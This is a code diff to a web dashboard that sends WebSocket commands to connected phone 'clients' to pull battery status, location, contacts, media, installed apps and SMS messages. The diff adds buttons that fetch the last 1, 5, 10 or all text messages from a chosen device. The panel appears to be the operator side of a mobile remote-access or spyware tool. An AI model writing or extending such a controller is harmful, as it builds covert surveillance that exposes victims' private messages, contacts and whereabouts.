@@ -135,9 +135,14 @@ function addClientBox(id, info, perms) {
         <button onclick="cmd('${id}','get_battery')">🔋 Battery</button>
         <button onclick="cmd('${id}','get_location')">📍 Location</button>
         <button onclick="cmd('${id}','get_contacts')">👥 Contacts</button>
-        <button onclick="cmd('${id}','get_sms')">✉️ SMS</button>
-        <button onclick="cmd('${id}','get_media')">🖼️ Media / Gallery</button>
         <button onclick="cmd('${id}','get_installed_apps')">📦 Installed Apps</button>
+        <button onclick="cmd('${id}','get_media')">🖼️ Media / Gallery</button>
+
+        <p class="section-title">-- SMS LIMIT --</p>
+        <button onclick="cmd('${id}','get_sms',{limit:1})">✉️ SMS 1</button>
+        <button onclick="cmd('${id}','get_sms',{limit:5})">✉️ SMS 5</button>
+        <button onclick="cmd('${id}','get_sms',{limit:10})">✉️ SMS 10</button>
+        <button onclick="cmd('${id}','get_sms',{limit:0})">✉️ SMS All</button>
     `;
     clientListDiv.appendChild(box);
     updatePerms(id, perms);
@@ -165,15 +170,14 @@ function removeClientBox(id) {
     }
 }
 
-function cmd(targetId, command) {
+function cmd(targetId, command, params = {}) {
     if (ws && ws.readyState === 1) {
-        ws.send(JSON.stringify({ targetId, command }));
-        log(`➡ Sent ${command} to ${targetId}`);
+        ws.send(JSON.stringify({ targetId, command, ...params }));
+        log(`➡ Sent ${command}${params.limit ? ' (limit ' + params.limit + ')' : ''} to ${targetId}`);
         clientLastSeen[targetId] = Date.now();
     } else log('WebSocket not connected.');
 }
 
-// Heartbeat timeout — 90 sec se purane client hatao (agar disconnect event miss ho)
 setInterval(() => {
     const now = Date.now();
     for (const id in clientLastSeen) {
